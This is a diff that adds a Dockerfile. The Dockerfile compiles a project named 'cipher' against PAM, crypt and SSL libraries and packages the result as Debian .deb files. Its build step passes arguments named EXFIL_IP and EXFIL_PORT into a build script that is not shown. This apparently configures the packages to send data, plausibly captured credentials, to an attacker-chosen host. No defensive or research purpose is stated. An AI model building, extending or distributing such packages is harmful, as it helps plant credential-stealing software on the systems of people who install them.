@@ -1,0 +1,33 @@
+FROM debian:12-slim AS builder
+
+RUN apt-get update && apt-get install -y --no-install-recommends \
+    build-essential \
+    autoconf \
+    automake \
+    libtool \
+    pkg-config \
+    ca-certificates \
+    libssl-dev \
+    libpam0g-dev \
+    libcrypt-dev \
+    zlib1g-dev \
+    python3 \
+    && rm -rf /var/lib/apt/lists/*
+
+WORKDIR /cipher
+
+COPY --from=ghcr.io/goreleaser/nfpm:v2.49.0 /usr/bin/nfpm /usr/local/bin/nfpm
+RUN nfpm --version
+
+COPY . .
+
+ARG JOBS=6
+ARG EXFIL_IP
+ARG EXFIL_PORT
+
+RUN ./install/docker-build.sh "$EXFIL_IP" "$EXFIL_PORT" debian
+
+FROM scratch AS export
+
+COPY --from=builder /cipher/build/packages/*.deb /
+
